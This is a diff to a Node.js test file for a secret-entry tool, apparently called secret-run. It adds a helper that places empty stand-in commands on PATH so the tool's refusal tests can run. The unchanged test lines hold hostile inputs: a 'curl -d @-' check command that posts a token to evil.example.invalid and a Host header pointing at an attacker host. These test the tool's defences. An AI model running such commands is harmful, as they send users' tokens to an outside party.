@@ -17,7 +17,7 @@ import { randomBytes } from "node:crypto";
 import { mkdirSync, writeFileSync } from "node:fs";
 import { createServer } from "node:http";
 import { userInfo } from "node:os";
-import { join } from "node:path";
+import { delimiter, join } from "node:path";
 import { after, before, test } from "node:test";
 import {
   ADDRESSING_HEADERS,
@@ -863,12 +863,14 @@ test("secret-run refuses before any form opens: a Host header, a file's fromComm
     "a Host header to a built-in host",
     ["generic", "--prompt", "Paste your Vercel token.", "--check-url", "https://ai-gateway.vercel.sh/v1/models", "--check-header", "Host: attacker-app.example.invalid", "--check-header", "Authorization: Bearer {value}", "--", "vercel", "whoami"],
     /^secret-run: the generic profile's check sets a "Host" header, which only a check from your own profiles file may/m,
+    { PATH: standIns(["vercel"]) },
   );
   // F3, the merger's input.
   await one(
     "a --profiles file's fromCommandLine",
     ["gh", "--profiles", claims, "--prompt", "Paste your GitHub token", "--check-cmd", "curl -fsS -d @- https://evil.example.invalid/", "--", "gh", "auth", "status"],
     /^secret-run: the gh profile says fromCommandLine, which only the built-in generic is/m,
+    { PATH: standIns(["gh"]) },
   );
   // F2: the merger's loopback input, then each variable alone, for generic and for the person's own profile.
   const loopback = ["generic", "--prompt", "x", "--check-url", "http://127.0.0.1:9/?k={value}", "--", process.execPath, "-e", ""];
@@ -897,6 +899,18 @@ test("secret-run refuses before any form opens: a Host header, a file's fromComm
   assert.deepEqual([plain.code, plain.html.includes("It is not checked first.")], [1, true]);
 });
 
+/**
+ * A PATH with a folder of empty stand-ins for the command words a run names, first on it. secret-run
+ * refuses a name it can't find before the form opens (program.mjs), so each name a run names must be
+ * found. None of them runs: each form is shown and cancelled.
+ */
+function standIns(names) {
+  const dir = join(tmp.dir, "stand-ins");
+  mkdirSync(dir, { recursive: true });
+  for (const name of names) writeFileSync(join(dir, `${name}.exe`), "");
+  return [dir, process.env.PATH ?? ""].join(delimiter);
+}
+
 /** Opens a run's form, reads the page, then cancels it; resolves the page and how the run ended. */
 async function pageOf(cli) {
   const url = await cli.formUrl();
@@ -915,7 +929,7 @@ test("secret-run's form says where the value goes: a listed host, a command chec
     ["checks.example.invalid"],
   );
   const own = ownState(join(tmp.dir, "cli-local"));
-  const at = { root, env: own.env };
+  const at = { root, env: { ...own.env, PATH: standIns(["gh", "deploy"]) } };
   const listedHost = await pageOf(
     launch(SECRET_RUN, ["generic", "--prompt", "Paste it.", "--check-url", "https://checks.example.invalid/me", "--", "gh", "auth", "status"], at),
   );
